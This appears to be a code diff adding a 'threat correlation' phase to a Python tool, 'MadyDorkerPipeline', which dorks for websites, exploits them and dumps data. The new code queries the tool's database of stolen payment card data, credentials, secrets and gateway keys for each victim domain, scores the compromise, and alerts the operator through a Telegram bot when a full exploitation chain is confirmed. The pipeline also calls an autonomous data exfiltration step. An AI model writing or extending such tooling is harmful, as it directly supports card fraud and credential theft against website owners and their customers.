@@ -82,6 +82,13 @@ except ImportError:
     ECOMMERCE_TARGETING_MAP = {}
     ALL_ECOMMERCE_DORKS = []
 
+# Phase 7g: Real-time threat correlation
+try:
+    from threat_correlator import get_correlator, ThreatCorrelator
+except ImportError:
+    get_correlator = None
+    ThreatCorrelator = None
+
 
 class MadyDorkerPipeline:
     """Main v7.1 pipeline: Generate → Search → Detect → Exploit → Dump → Report.
@@ -293,6 +300,9 @@ class MadyDorkerPipeline:
             
             # ═══════ PHASE 7e: Autonomous Data Exfiltration ═══════
             await self._auto_exfiltrate_sensitive_data(url)
+
+            # ═══════ PHASE 7g: Real-Time Threat Correlation ═══════
+            await self._auto_threat_correlation(url)
         
         except Exception as e:
             self.logger.error(f"[Pipeline] Error processing {url}: {e}")
@@ -1048,7 +1058,111 @@ class MadyDorkerPipeline:
         """
         if app_path not in self._mobile_apps_to_scan:
             self._mobile_apps_to_scan.append(app_path)
-    
+
+    # ═══════════════ PHASE 7g: AUTONOMOUS THREAT CORRELATION ═══════════════
+
+    async def _auto_threat_correlation(self, url: str):
+        """Phase 7g: Correlate all findings for this URL into an exploitation chain.
+
+        Runs after all other auto-processors so it sees the full picture per URL.
+        Auto-escalates via DM when a complete chain is detected for the first time.
+        """
+        if get_correlator is None:
+            return
+        try:
+            correlator = get_correlator(self.config.db_path if hasattr(self.config, "db_path") else "dorker.db")
+
+            # Gather counts from DB for this URL's domain
+            from urllib.parse import urlparse
+            parsed = urlparse(url if url.startswith("http") else "http://" + url)
+            domain = parsed.netloc.lower().lstrip("www.")
+
+            # Quick per-domain count query
+            try:
+                import sqlite3
+                db_path = self.config.db_path if hasattr(self.config, "db_path") else "dorker.db"
+                conn = sqlite3.connect(db_path)
+                cards = conn.execute(
+                    "SELECT COUNT(*) FROM card_data WHERE url LIKE ?",
+                    (f"%{domain}%",)
+                ).fetchone()[0]
+                creds = conn.execute(
+                    "SELECT COUNT(*) FROM credentials WHERE url LIKE ?",
+                    (f"%{domain}%",)
+                ).fetchone()[0]
+                secrets = conn.execute(
+                    "SELECT COUNT(*) FROM found_secrets WHERE url LIKE ?",
+                    (f"%{domain}%",)
+                ).fetchone()[0]
+                keys = conn.execute(
+                    "SELECT COUNT(*) FROM gateway_keys WHERE url LIKE ?",
+                    (f"%{domain}%",)
+                ).fetchone()[0]
+                conn.close()
+            except Exception:
+                cards = creds = secrets = keys = 0
+
+            severity = "low"
+            event = "url_processed"
+            if cards > 0:
+                severity = "critical"
+                event = "card_found"
+            elif creds > 0 or keys > 0:
+                severity = "high"
+                event = "cred_found" if creds > 0 else "key_found"
+            elif secrets > 0:
+                severity = "medium"
+                event = "secret_found"
+
+            was_complete_before = False
+            existing = correlator.get_chain(domain)
+            if existing:
+                was_complete_before = existing.chain_complete
+
+            chain = correlator.correlate_url(
+                url=url,
+                event_type=event,
+                detail=f"cards={cards} creds={creds} secrets={secrets} keys={keys}",
+                severity=severity,
+                phase="7g",
+                data={"cards": cards, "creds": creds, "secrets": secrets, "keys": keys},
+            )
+
+            self.logger.debug(
+                f"[Phase 7g] {domain} — risk={chain.risk_score:.0f} "
+                f"complete={chain.chain_complete} steps={len(chain.steps)}"
+            )
+
+            # Auto-escalate: first time chain becomes complete + high risk
+            if chain.chain_complete and not was_complete_before and chain.risk_score >= 60:
+                await self._send_chain_alert(chain)
+
+        except Exception as e:
+            self.logger.debug(f"[Phase 7g] Correlation error: {e}")
+
+    async def _send_chain_alert(self, chain):
+        """DM the operator when a full exploitation chain is confirmed."""
+        try:
+            bot = getattr(self, "_bot", None) or getattr(self, "telegram_bot", None)
+            chat_id = getattr(self, "_report_chat_id", None) or getattr(self, "telegram_chat_id", 6710320744)
+            if bot is None:
+                return
+            msg = (
+                f"🚨 <b>FULL CHAIN CONFIRMED</b> 🚨\n\n"
+                f"<b>Target:</b> {chain.domain}\n"
+                f"<b>Risk:</b> {chain.risk_score:.0f}/100\n"
+                f"<b>Cards:</b> {chain.cards_found}  |  "
+                f"<b>Creds:</b> {chain.creds_found}  |  "
+                f"<b>Keys:</b> {chain.keys_found}\n"
+                f"<b>Steps:</b> {len(chain.steps)}\n"
+                f"<b>Tags:</b> {', '.join(chain.tags[:6]) or 'none'}\n\n"
+                f"Use /correlate {chain.domain} for full report."
+            )
+            await bot.send_message(chat_id=chat_id, text=msg, parse_mode="HTML")
+            self.logger.info(f"[Phase 7g] Chain alert sent for {chain.domain}")
+        except Exception as e:
+            self.logger.debug(f"[Phase 7g] Alert send error: {e}")
+
     def pause(self):
         """Pause the pipeline."""
         self.paused = True
